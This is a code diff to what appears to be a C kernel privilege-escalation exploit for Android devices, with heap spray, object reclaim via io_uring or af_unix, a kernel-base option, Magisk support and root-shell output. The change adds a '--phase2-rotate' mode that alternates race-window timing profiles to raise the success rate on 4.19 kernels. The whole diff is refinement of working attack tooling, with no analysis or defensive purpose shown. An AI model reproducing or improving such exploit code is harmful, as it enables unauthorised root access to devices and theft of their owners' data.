@@ -129,6 +129,8 @@ extern const unsigned char _binary_postex_sh_end[];
 #define TUNE_FAST_SPINS        7
 #define PHASE2_FOCUS_BROAD_ATTEMPTS  256
 #define PHASE2_FOCUS_NARROW_ATTEMPTS 512
+#define PHASE2_ROTATE_MAIN_ATTEMPTS  512
+#define PHASE2_ROTATE_ALT_ATTEMPTS   128
 
 #define MAX_POOL 2048
 #define MAX_SPRAY 32
@@ -287,6 +289,10 @@ static int g_phase1_attempt = -1;
 static uint64_t g_winning_timer_ns;
 static uint64_t g_winning_spin_ns;
 static int g_phase2_expanded;
+static int g_phase2_rotate;
+static int g_phase2_rot_active;
+static int g_phase2_rot_band = -1;
+static uint64_t g_phase2_rot_cycle_start;
 static int g_close_range_bad;
 
 /* optional output tee */
@@ -1123,14 +1129,19 @@ static void perf_report(const char *tag)
 	       (unsigned long long)g_perf.step_attempts);
 }
 
+static void tune_apply_profile(const struct tune_stage *s)
+{
+	g_timeout_ns = s->timer_ns;
+	g_spin_base_ns = s->spin_base_ns;
+	g_spin_step_ns = s->spin_step_ns;
+	g_spin_period = s->spin_period;
+}
+
 static void tune_apply_stage(int idx)
 {
 	if (idx < 0 || idx >= g_tune_stage_count)
 		idx = 0;
-	g_timeout_ns = g_tune_stages[idx].timer_ns;
-	g_spin_base_ns = g_tune_stages[idx].spin_base_ns;
-	g_spin_step_ns = g_tune_stages[idx].spin_step_ns;
-	g_spin_period = g_tune_stages[idx].spin_period;
+	tune_apply_profile(&g_tune_stages[idx]);
 	g_tune_stage_idx = idx;
 }
 
@@ -3362,7 +3373,8 @@ static void usage(const char *p)
 		"usage: %s [-t <target.json|targets_dir>] [-a attempts] [-n pool] [-s scans]\n"
 		"          [-d delay_us] [-S spin_base] [-W spin_step] [-P spin_period]\n"
 		"          [-r spray] [-v] [--tune] [--no-cache] [-l FILE|--log FILE]\n"
-		"          [--auto-log] [-M|--magisk] [-c cmd] [-R] [-k kbase_hex] [-u uid]\n"
+		"          [--auto-log] [--phase2-rotate] [-M|--magisk] [-c cmd] [-R]\n"
+		"          [-k kbase_hex] [-u uid]\n"
 		"          [--reclaim auto|io_uring|af_unix]\n"
 		"\n"
 		"  -t  target JSON file, or a directory of target JSONs (a directory is\n"
@@ -3377,6 +3389,9 @@ static void usage(const char *p)
 		"                 the target/CLI baseline, and save the winning profile to\n"
 		"                 " TUNE_CACHE_PATH " after root.\n"
 		"  --no-cache     do not load or save the tuning cache.\n"
+		"  --phase2-rotate  experimental 4.19 Phase 2 fallback: after the focus\n"
+		"                 tail, alternate the winning wide band with the\n"
+		"                 long-timer profile (timer 8000, spin 6000..6300).\n"
 		"  -l, --log FILE tee all output (stdout+stderr and root-shell output) to FILE.\n"
 		"  --auto-log     tee all output to a timestamped file under /data/local/tmp;\n"
 		"                 the exact path is printed by the tool.\n"
@@ -3403,6 +3418,7 @@ int main(int argc, char **argv)
 		const char *log_path;
 		const char *run_cmd;
 		int auto_log, verbose, magisk, reboot, tune, no_cache;
+		int phase2_rotate;
 		int max_attempts, pool, scans, spray, drop_uid;
 		int has_max_attempts, has_pool, has_scans, has_spray;
 		int manual_timing;
@@ -3502,6 +3518,8 @@ int main(int argc, char **argv)
 			cli.tune = 1;
 		} else if (!strcmp(a, "--no-cache")) {
 			cli.no_cache = 1;
+		} else if (!strcmp(a, "--phase2-rotate")) {
+			cli.phase2_rotate = 1;
 		} else if ((!strcmp(a, "-l") || !strcmp(a, "--log")) &&
 			   i + 1 < argc) {
 			cli.log_path = argv[++i];
@@ -3523,6 +3541,7 @@ int main(int argc, char **argv)
 	g_verbose = cli.verbose;
 	g_tune = cli.tune;
 	g_no_cache = cli.no_cache;
+	g_phase2_rotate = cli.phase2_rotate;
 	if (cli.log_path)
 		start_log_tee(cli.log_path);
 	else if (cli.auto_log) {
@@ -3531,9 +3550,9 @@ int main(int argc, char **argv)
 	}
 	if (g_verbose) {
 		printf("[*] launch: uid=%d cpus_allowed=%#llx verbose=1 tune=%d "
-		       "no_cache=%d\n", (int)g_launch_uid,
+		       "no_cache=%d phase2_rotate=%d\n", (int)g_launch_uid,
 		       (unsigned long long)g_launch_cpu_mask,
-		       g_tune, g_no_cache);
+		       g_tune, g_no_cache, g_phase2_rotate);
 	}
 
 	if (!target_arg) {
@@ -3782,26 +3801,94 @@ int main(int argc, char **argv)
 
 			if (ws->spin_period > g_spin_period &&
 			    (uint64_t)(i - phase2_start) >= after) {
-				g_timeout_ns = ws->timer_ns;
-				g_spin_base_ns = ws->spin_base_ns;
-				g_spin_step_ns = ws->spin_step_ns;
-				g_spin_period = ws->spin_period;
-				g_tune_stage_start = (uint64_t)i;
 				g_phase2_expanded = 1;
-				printf("[+] phase2 timing fallback: stage %d/%d "
-				       "'%s' timer_ns=%llu spin=%llu..%llu "
-				       "step=%llu period=%llu (after %llu focus "
-				       "attempts)\n",
-				       g_tune_frozen_stage + 1,
-				       g_tune_stage_count, ws->name,
-				       (unsigned long long)ws->timer_ns,
-				       (unsigned long long)ws->spin_base_ns,
-				       (unsigned long long)tune_spin_last(
-					       ws->spin_base_ns, ws->spin_step_ns,
-					       ws->spin_period),
-				       (unsigned long long)ws->spin_step_ns,
-				       (unsigned long long)ws->spin_period,
-				       (unsigned long long)after);
+				if (g_phase2_rotate && ws->timer_ns < 4000 &&
+				    ws->spin_period >= 32) {
+					g_phase2_rot_active = 1;
+					g_phase2_rot_band = -1;
+					g_phase2_rot_cycle_start = (uint64_t)i;
+					printf("[+] phase2 timing rotation enabled: "
+					       "stage %d/%d '%s' main timer_ns=%llu "
+					       "spin=%llu..%llu period=%llu "
+					       "(%d attempts); alt 'long-timer-probe' "
+					       "timer_ns=8000 spin=6000..6300 "
+					       "period=13 (%d attempts)\n",
+					       g_tune_frozen_stage + 1,
+					       g_tune_stage_count, ws->name,
+					       (unsigned long long)ws->timer_ns,
+					       (unsigned long long)ws->spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       ws->spin_base_ns,
+						       ws->spin_step_ns,
+						       ws->spin_period),
+					       (unsigned long long)ws->spin_period,
+					       PHASE2_ROTATE_MAIN_ATTEMPTS,
+					       PHASE2_ROTATE_ALT_ATTEMPTS);
+				} else {
+					tune_apply_profile(ws);
+					g_tune_stage_start = (uint64_t)i;
+					printf("[+] phase2 timing fallback: "
+					       "stage %d/%d '%s' timer_ns=%llu "
+					       "spin=%llu..%llu step=%llu "
+					       "period=%llu (after %llu focus "
+					       "attempts)\n",
+					       g_tune_frozen_stage + 1,
+					       g_tune_stage_count, ws->name,
+					       (unsigned long long)ws->timer_ns,
+					       (unsigned long long)ws->spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       ws->spin_base_ns,
+						       ws->spin_step_ns,
+						       ws->spin_period),
+					       (unsigned long long)ws->spin_step_ns,
+					       (unsigned long long)ws->spin_period,
+					       (unsigned long long)after);
+				}
+			}
+		}
+		if (g_phase == 2 && g_phase2_rot_active &&
+		    g_tune_frozen_stage >= 0 &&
+		    g_tune_frozen_stage < g_tune_stage_count) {
+			const struct tune_stage *ws =
+				&g_tune_stages[g_tune_frozen_stage];
+			uint64_t cycle = PHASE2_ROTATE_MAIN_ATTEMPTS +
+					 PHASE2_ROTATE_ALT_ATTEMPTS;
+			uint64_t pos = ((uint64_t)i -
+					g_phase2_rot_cycle_start) % cycle;
+			int band = pos < PHASE2_ROTATE_MAIN_ATTEMPTS ? 0 : 1;
+
+			if (band != g_phase2_rot_band) {
+				if (band == 0) {
+					tune_apply_profile(ws);
+					printf("[+] phase2 timing rotation: "
+					       "band='%s' timer_ns=%llu "
+					       "spin=%llu..%llu step=%llu "
+					       "period=%llu (%d attempts)\n",
+					       ws->name,
+					       (unsigned long long)ws->timer_ns,
+					       (unsigned long long)ws->spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       ws->spin_base_ns,
+						       ws->spin_step_ns,
+						       ws->spin_period),
+					       (unsigned long long)ws->spin_step_ns,
+					       (unsigned long long)ws->spin_period,
+					       PHASE2_ROTATE_MAIN_ATTEMPTS);
+				} else {
+					struct tune_stage alt = {
+						"long-timer-probe", 8000, 6000,
+						25, 13
+					};
+
+					tune_apply_profile(&alt);
+					printf("[+] phase2 timing rotation: "
+					       "band='long-timer-probe' "
+					       "timer_ns=8000 spin=6000..6300 "
+					       "step=25 period=13 (%d attempts)\n",
+					       PHASE2_ROTATE_ALT_ATTEMPTS);
+				}
+				g_tune_stage_start = (uint64_t)i;
+				g_phase2_rot_band = band;
 			}
 		}
 		spin_index = i - (int)g_tune_stage_start;
@@ -3846,6 +3933,8 @@ int main(int argc, char **argv)
 					g_spin_period = 5;
 					g_tune_stage_start = (uint64_t)i;
 					g_phase2_expanded = 0;
+					g_phase2_rot_active = 0;
+					g_phase2_rot_band = -1;
 					printf("[+] phase2 timing focus: timer_ns=%llu "
 					       "spin=%llu..%llu step=%llu period=5 "
 					       "(winning spin_ns=%llu)\n",
